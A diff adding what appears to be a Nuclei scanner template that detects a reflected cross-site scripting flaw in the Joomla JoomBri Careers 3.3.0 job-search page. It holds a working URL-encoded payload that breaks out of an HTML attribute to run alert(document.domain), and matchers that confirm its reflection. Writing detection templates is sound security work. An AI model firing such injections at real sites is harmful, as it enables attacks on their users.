@@ -1,0 +1,25 @@
+id: joomla-joombri-careers-xss
+info:
+  name: Joomla JoomBri Careers 3.3.0 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - packetstorm
+  - xss
+  - joomla
+  - joombri
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/for-jobseekers/search-jobs?keyword=l9x1q%22onfocus%3D%22alert(document.domain)%22autofocus%3D%22ak5aghi5u9p'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, "alert(document.domain)") && contains(body, "Joomla") && contains(tolower(body), "joombri")
+    - contains(content_type, "text/html")
+    - status_code == 200
+    condition: and
+fingerprint:
+  technologies:
+  - joomla
